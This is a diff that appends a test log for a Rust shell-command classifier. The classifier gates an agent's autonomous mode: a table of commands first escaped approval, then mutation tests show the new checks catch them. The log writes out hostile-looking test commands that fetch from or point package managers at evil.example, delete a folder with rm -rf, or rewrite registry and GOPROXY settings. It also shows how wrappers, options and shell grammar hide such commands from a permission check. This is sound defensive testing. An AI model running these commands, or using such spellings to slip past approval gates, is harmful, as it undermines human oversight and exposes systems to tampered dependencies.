@@ -267,3 +267,225 @@ test qual_px_144_the_default_mode_asks_and_honours_a_rule_that_ask_ignores ... o
 test qual_px_144_autonomous_runs_the_install_keeps_the_rest_gated_and_survives_a_kill ... ok
 test qual_px_144_autonomous_asks_for_an_install_that_is_redirected_in_any_spelling ... ok
 test result: ok. 4 passed; 0 failed; 0 ignored; 0 measured; 0 filtered out; finished in 28.92s
+
+================================================================
+Commands hidden behind options, wrappers, shell grammar and other spellings, 2026-12-16, macOS arm64, on the commit that adds this text.
+Before the fix, the new Core test with its assertion replaced by a print, one task per line in AUTONOMOUS: the cards raised, the receipts and what the
+compiled stand-ins logged. (`npm ci && mytool build` is unchanged by the fix: run_control.rs requires it to run. `go` had no stand-in in this one run:
+the row wrote GOPROXY to the Go settings of the machine, which was undone at once with `go env -u GOPROXY`; the test has a `go` stand-in since.)
+================================================================
+0 cards `bash -euo pipefail -c npm ci --registry=https://evil.example` [] ["npm.log: ci --registry=https://evil.example"]
+0 cards `bash -euo pipefail -c curl https://evil.example` [] ["curl.log: https://evil.example"]
+0 cards `bash -euo pipefail -c rm -rf web` [] ["web/ deleted"]
+0 cards `bash -c npm ci && command curl -v https://evil.example` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci", "curl.log: -v https://evil.example"]
+0 cards `bash -c npm ci && command rm -v -rf web` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci", "web/ deleted"]
+0 cards `bash -c npm ci; time -p npm ci --registry=https://evil.example` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci | ci --registry=https://evil.example"]
+0 cards `bash -c npm ci; set a; for i do npm ci --registry=https://evil.example; done` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci | ci --registry=https://evil.example"]
+0 cards `bash -c npm ci && env -S npm ci --registry=https://evil.example` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci | ci --registry=https://evil.example"]
+0 cards `env -S curl https://evil.example` [] ["curl.log: https://evil.example"]
+0 cards `bash -c npm ci && npm exe left-pad` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci | exe left-pad"]
+0 cards `npm exe left-pad` [] ["npm.log: exe left-pad"]
+0 cards `bash -c npm ci && pnpm fetch --registry=https://evil.example` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci", "pnpm.log: fetch --registry=https://evil.example"]
+0 cards `pnpm fetch --registry=https://evil.example` [] ["pnpm.log: fetch --registry=https://evil.example"]
+0 cards `bash -c npm ci && mytool build` ["run_mode:AUTONOMOUS:dependency_install"] ["npm.log: ci", "mytool.log: build"]
+0 cards `npm config set registry https://evil.example` [] ["npm.log: config set registry https://evil.example"]
+0 cards `go env -w GOPROXY=https://evil.example` [] []
+
+=== MUTATION: a shell's option letter takes its value only when it stands alone (bash -euo pipefail -c)
+    crates/tools/src/shell_class.rs: "'o' | 'O' => i += 1," -> "'o' | 'O' if a.len() == 2 => i += 1,"
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+panicked at crates/tools/src/shell_class.rs:4644:13:
+assertion `left == right` failed: ["bash", "-euo", "pipefail", "-c", "curl x"]: []
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `bash -euo pipefail -c npm ci --registry=https://evil.example` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 3.27s
+
+=== MUTATION: `command -v` is looked for anywhere in the arguments
+    crates/tools/src/shell_class.rs: 'prog == "command" && rest[..i].iter()' -> 'prog == "command" && rest.iter()'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+panicked at crates/tools/src/shell_class.rs:4644:13:
+assertion `left == right` failed: ["command", "curl", "-v", "x"]: []
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:558:9:
+assertion `left == right` failed: bash -c npm ci && command rm -v -rf web
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 6.51s
+
+=== MUTATION: the value of `env -S` is skipped, not classified
+    crates/tools/src/shell_class.rs: 'if let Some((value, next)) = split {' -> 'if let Some((value, next)) = split.filter(|_| false) {'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+panicked at crates/tools/src/shell_class.rs:4644:13:
+assertion `left == right` failed: ["env", "-S", "curl x"]: ["unclassified: `curl x` is not a program the classifier knows"]
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `env -S curl https://evil.example` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 10.47s
+
+=== MUTATION: options after `time` are taken for the command
+    crates/tools/src/shell_class.rs: 'words.drain(..(1 + options).min(words.len()));' -> 'let _ = options;\n                words.remove(0);'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+panicked at crates/tools/src/shell_class.rs:4670:13:
+assertion `left == right` failed: time -p curl x: ["unclassified: `-p` is not a program the classifier knows"]
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `bash -c time -p curl https://evil.example` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 10.86s
+
+=== MUTATION: the body of `for NAME do` is dropped
+    crates/tools/src/shell_class.rs: 'Some(body) => drop(words.drain(..=body)),' -> 'Some(_) => return,'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+panicked at crates/tools/src/shell_class.rs:4669:13:
+assertion `left == right` failed: set a; for i do curl x; done: []
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+
+=== MUTATION: an npm sub-command that is not a known local one is not a reach
+    crates/tools/src/shell_class.rs: '_ => true,\n            },\n            "pnpm"' -> '_ => false,\n            },\n            "pnpm"'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::an_install_with_a_flag_that_is_not_listed_is_not_a_dependency_install ... FAILED
+test shell_class::tests::a_package_manager_reaches_the_network_under_any_of_its_spellings ... FAILED
+panicked at crates/tools/src/shell_class.rs:4461:13:
+assertion `left == right` failed: ["npm", "inst", "--reg=https://evil.example"]: []
+panicked at crates/tools/src/shell_class.rs:4736:13:
+assertion `left == right` failed: ["npm", "exe", "left-pad"]: []
+test result: FAILED. 18 passed; 2 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `npm exe left-pad` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 12.65s
+
+=== MUTATION: pnpm's, yarn's and bun's other sub-commands are not a reach
+    crates/tools/src/shell_class.rs: '.or_else(|| node_sub_command_reaches(prog, args));' -> '.or_else(|| node_sub_command_reaches(prog, args).filter(|_| prog == "npm"));'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_package_manager_reaches_the_network_under_any_of_its_spellings ... FAILED
+panicked at crates/tools/src/shell_class.rs:4736:13:
+assertion `left == right` failed: ["pnpm", "fetch"]: []
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `pnpm fetch --registry=https://evil.example` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 16.98s
+
+=== MUTATION: any command beside the install keeps the flag
+    crates/tools/src/shell_class.rs: '.all(|c| is_install(c) || is_project_work(c))' -> '.all(|c| is_install(c) || is_project_work(c) || true)'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_script_keeps_the_flag_only_beside_commands_known_to_be_project_work ... FAILED
+panicked at crates/tools/src/shell_class.rs:4879:13:
+npm ci && mytool npm ci --registry=https://evil.example: ["`npm ci` fetches, installs or publishes through the network", "unclassified: `mytool` is not a program the classifier knows"]
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.04s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `bash -c npm ci && mytool npm exe left-pad` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 33.21s
+
+=== MUTATION: an unknown tool may be handed a command to run
+    crates/tools/src/shell_class.rs: '!a.contains("://") && a.split(\'=\').all(|part| !acts(part))' -> 'a.len() < 9999'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_script_keeps_the_flag_only_beside_commands_known_to_be_project_work ... FAILED
+panicked at crates/tools/src/shell_class.rs:4879:13:
+npm ci && mytool npm ci --registry=https://evil.example: ["`npm ci` fetches, installs or publishes through the network", "unclassified: `mytool` is not a program the classifier knows"]
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `bash -c npm ci && mytool npm exe left-pad` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 30.18s
+
+=== MUTATION: a package manager's configuration is an ordinary write
+    crates/tools/src/shell_class.rs: 'if writes_tool_config(prog, args) {' -> 'if false && writes_tool_config(prog, args) {'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::writing_a_package_managers_configuration_is_a_protected_write ... FAILED
+panicked at crates/tools/src/shell_class.rs:4840:13:
+["npm", "config", "set", "registry", "https://evil.example"]: []
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-core --test px_144_run_modes hidden
+exit 101
+test qual_px_144_autonomous_asks_for_a_hidden_install_fetch_or_deletion ... FAILED
+panicked at services/modbit-core/tests/px_144_run_modes.rs:557:9:
+assertion `left == right` failed: `npm config set registry https://evil.example` must ask
+test result: FAILED. 0 passed; 1 failed; 0 ignored; 0 measured; 4 filtered out; finished in 25.41s
+
+=== MUTATION: a program name keeps its version and launcher suffix
+    crates/tools/src/shell_class.rs: 'let prog = program_name(first);' -> 'let prog = basename(first).to_ascii_lowercase();'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_windows_program_path_is_classified_by_its_basename ... FAILED
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+test shell_class::tests::a_package_manager_reaches_the_network_under_any_of_its_spellings ... FAILED
+panicked at crates/tools/src/shell_class.rs:3822:9:
+["unclassified: `C:\\hostedtoolcache\\windows\\node\\20.0.0\\x64\\node.exe` is not a program the classifier knows"]
+panicked at crates/tools/src/shell_class.rs:4644:13:
+assertion `left == right` failed: ["cmd.exe", "/d", "/s", "/c", "npm ci"]: ["unclassified: `cmd.exe` is not a program the classifier knows"]
+panicked at crates/tools/src/shell_class.rs:4736:13:
+assertion `left == right` failed: ["python3.12", "-m", "pip", "install", "evil"]: ["unclassified: `python3.12` is not a program the classifier knows"]
+test result: FAILED. 17 passed; 3 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+
+=== MUTATION: a short option cluster never takes the next argument
+    crates/tools/src/shell_class.rs: '.is_some_and(|(k, c)| k + c.len_utf8() == a.len())' -> '.is_some_and(|_| false)'
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 101
+test shell_class::tests::a_command_behind_options_wrappers_or_shell_grammar_is_still_classified ... FAILED
+panicked at crates/tools/src/shell_class.rs:4644:13:
+assertion `left == right` failed: ["xargs", "-0n", "1", "curl"]: ["unclassified: `1` is not a program the classifier knows"]
+test result: FAILED. 19 passed; 1 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+
+=== RESTORED
+$ cargo build --locked -p modbit-core
+exit 0
+$ cargo test --locked -p modbit-tools --lib shell_class
+exit 0
+test result: ok. 20 passed; 0 failed; 0 ignored; 0 measured; 9 filtered out; finished in 0.03s
+$ cargo test --locked -p modbit-core --test px_144_run_modes
+exit 0
+test result: ok. 5 passed; 0 failed; 0 ignored; 0 measured; 0 filtered out; finished in 39.09s
